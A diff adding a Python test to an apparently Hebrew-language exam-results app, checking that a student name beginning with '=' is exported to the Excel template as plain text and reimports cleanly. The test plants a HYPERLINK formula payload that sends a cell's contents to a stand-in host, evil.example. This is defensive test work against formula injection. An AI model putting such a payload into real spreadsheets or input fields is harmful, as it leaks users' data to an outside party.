@@ -41,6 +41,40 @@ def test_attendance_template_downloads(client, as_, db):
     assert r.content[:2] == b"PK"
 
 
+def test_results_template_with_formula_like_name_stays_text_and_reimports(client, as_, db):
+    """FIX32 (#284): שם שמתחיל ב-= יוצא בתבנית כטקסט, והתבנית שירדה נקלטת שוב בלי בעיה."""
+    from openpyxl import load_workbook
+
+    from tests.test_attendance import COORD, SEC, make_exam, students_of
+    eid = make_exam(db)
+    st = students_of(db, eid)[0]
+    old = st.first_name
+    st.first_name = '=HYPERLINK("http://evil.example/?x="&A2,"לחצי")'
+    db.commit()
+    try:
+        r = client.get(f"/api/events/{eid}/results/template.xlsx", headers=as_(COORD))
+        assert r.status_code == 200
+        wb = load_workbook(io.BytesIO(r.content))
+        ws = wb.active
+        row = next(row for row in ws.iter_rows(min_row=2) if str(row[0].value) == st.national_id)
+        assert row[1].data_type == "s" and row[1].value.startswith("=HYPERLINK")
+        row[2].value = "נכחה"
+        buf = io.BytesIO()
+        wb.save(buf)
+        h = as_(SEC)
+        p = client.post(f"/api/events/{eid}/results/import", headers=h, files={"file": ("results.xlsx", buf.getvalue())})
+        assert p.status_code == 200, p.text
+        # שאר התלמידות בתבנית בלי נוכחות ולכן בשגיאות; התלמידה עם השם נקלטה כרגיל
+        ok = p.json()["ok"]
+        assert len(ok) == 1 and ok[0]["row"]["ת\"ז"] == st.national_id, p.json()
+        assert all(e["row"]["ת\"ז"] != st.national_id for e in p.json()["errors"])
+        c = client.post(f"/api/imports/{p.json()['import_id']}/commit", headers=h)
+        assert c.status_code == 200 and c.json()["saved"] == 1, c.text
+    finally:
+        st.first_name = old
+        db.commit()
+
+
 # ---------------- משימה 010: רכיב הייבוא, שלב 1 (העלאה ותצוגה מקדימה) ----------------
 
 import os  # noqa: E402
